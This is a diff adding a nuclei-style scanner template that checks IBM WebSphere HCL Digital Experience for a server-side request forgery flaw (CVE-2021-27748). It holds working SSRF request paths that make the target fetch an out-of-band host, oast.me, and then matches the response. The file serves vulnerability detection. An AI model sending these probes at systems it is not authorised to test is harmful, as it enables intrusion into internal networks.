@@ -1,0 +1,48 @@
+id: ibm-websphere-ssrf
+name: IBM WebSphere HCL Digital Experience - Server-Side Request Forgery
+author: pdteam
+severity: high
+description: IBM WebSphere HCL Digital Experience is vulnerable to server-side request forgery that impacts on-premise deployments and containers.
+tags:
+- hcl
+- ibm
+- ssrf
+- websphere
+- vuln
+- nuclei
+references:
+- https://blog.assetnote.io/2021/12/26/chained-ssrf-websphere/
+- https://support.hcltechsw.com/csm?id=kb_article&sysparm_article=KB0095665
+- https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2021-27748
+info:
+  remediation: 'Apply the latest security patches or updates provided by IBM to mitigate this vulnerability.
+
+    '
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: true
+  max-redirects: 2
+- method: GET
+  path:
+  - /docpicker/internal_proxy/http/oast.me
+  - /wps/PA_WCM_Authoring_UI/proxy/http/oast.me
+  redirects: true
+  max-redirects: 2
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - Interactsh Server
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "IBM WebSphere Portal")
